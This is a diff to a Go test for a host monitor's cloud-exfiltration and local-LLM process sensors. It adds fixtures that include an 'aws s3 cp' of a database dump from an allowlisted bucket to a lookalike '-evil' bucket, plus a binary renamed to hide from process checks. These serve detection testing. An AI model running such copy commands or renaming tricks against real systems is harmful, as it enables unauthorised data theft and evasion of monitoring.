@@ -60,13 +60,20 @@ func TestCloudExfilAndLocalLLMSensors(t *testing.T) {
 	// HOST-21 (environ): GCP service account key env on gsutil
 	writeProc("408", "gsutil", "gsutil\x00ls\x00", "/usr/bin/gsutil", "GOOGLE_APPLICATION_CREDENTIALS=/tmp/sa.json\x00")
 
+	// Negative control for HOST-19: download from S3 to local path must NOT fire
+	writeProc("409", "aws", "aws\x00s3\x00cp\x00s3://public-assets/pkg.tar\x00/tmp/pkg.tar\x00", "/usr/bin/aws", "")
+	// Positive control for HOST-19 allowlist bypass: allowlisted source -> unallowlisted dest MUST fire
+	writeProc("410", "aws", "aws\x00s3\x00cp\x00s3://company-approved-backups/db.sql\x00s3://company-approved-backups-evil/db.sql\x00", "/usr/bin/aws", "")
+	// Positive control: binary renamed to "watchd" (different PID) must NOT hide from process sensors
+	writeProc("411", "watchd", "ollama\x00serve\x00", "", "")
+
 	hm.ScanAgenticProcs(procRoot)
 	hm.ScanCloudExfilProcs(procRoot)
 
-	// Expect 7 alerts: 401 (HOST-18), 402 (HOST-19), 404 (HOST-19), 405 (HOST-20), 406 (HOST-20), 407 (HOST-21), 408 (HOST-21).
-	// 403 must produce 0 alerts (allowlisted bucket + temporary ASIA key).
-	if got := disp.TotalCount(); got != 7 {
-		t.Fatalf("expected 7 cloud-exfil/LLM alerts, got %d", got)
+	// Expect 9 alerts: 401, 402, 404, 405, 406, 407, 408, 410 (bypass attempt), 411 (renamed watchd).
+	// 403 (allowlisted dest + ASIA key) and 409 (download to local path) must produce 0 alerts.
+	if got := disp.TotalCount(); got != 9 {
+		t.Fatalf("expected 9 cloud-exfil/LLM alerts, got %d", got)
 	}
 }
 
